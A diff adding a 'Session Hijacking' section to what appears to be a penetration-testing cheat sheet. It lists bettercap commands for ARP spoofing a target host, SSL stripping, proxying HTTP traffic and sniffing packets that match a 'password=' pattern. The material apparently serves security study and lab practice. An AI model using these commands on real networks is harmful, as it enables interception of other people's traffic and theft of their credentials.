@@ -385,6 +385,28 @@ run
 <ctrl+z>
 ```
 
+# Session Hijacking
+
+## Linux
+
+Intercept HTTP Traffic using `bettercap`.
+```bash
+bettercap -h
+bettercap -iface eth0
+```
+| Option | Description |
+|--|--|
+| `help` | View the list of available modules. |
+| `net.probe on` | Send different types of probe packets to each IP in the current subnet for the net.recon module to detect them. |
+| `net.recon on` | Periodically reading the system ARP table to detect new hosts on the network. |
+| `set http.proxy.sslstrip true` | Enables SSL stripping. |
+| `set arp.spoof.internal true` | Spoofs the local connections among computers of the internal network. |
+| `set arp.spoof.targets 10.10.1.11` | Spoofs the IP address of the target host. |
+| `http.proxy on` | Initiates http proxy. |
+| `arp.spoof on` | Initiates ARP spoofing. |
+| `net.sniff on` | Performing sniffing on the network. |
+| `set net.sniff.regexp '.*password=.+'` | Only consider the packets sent with a payload matching the given regular expression. |
+
 # Tools with a lot of features and deserved a standalone page
 
 | Name | Child Page |
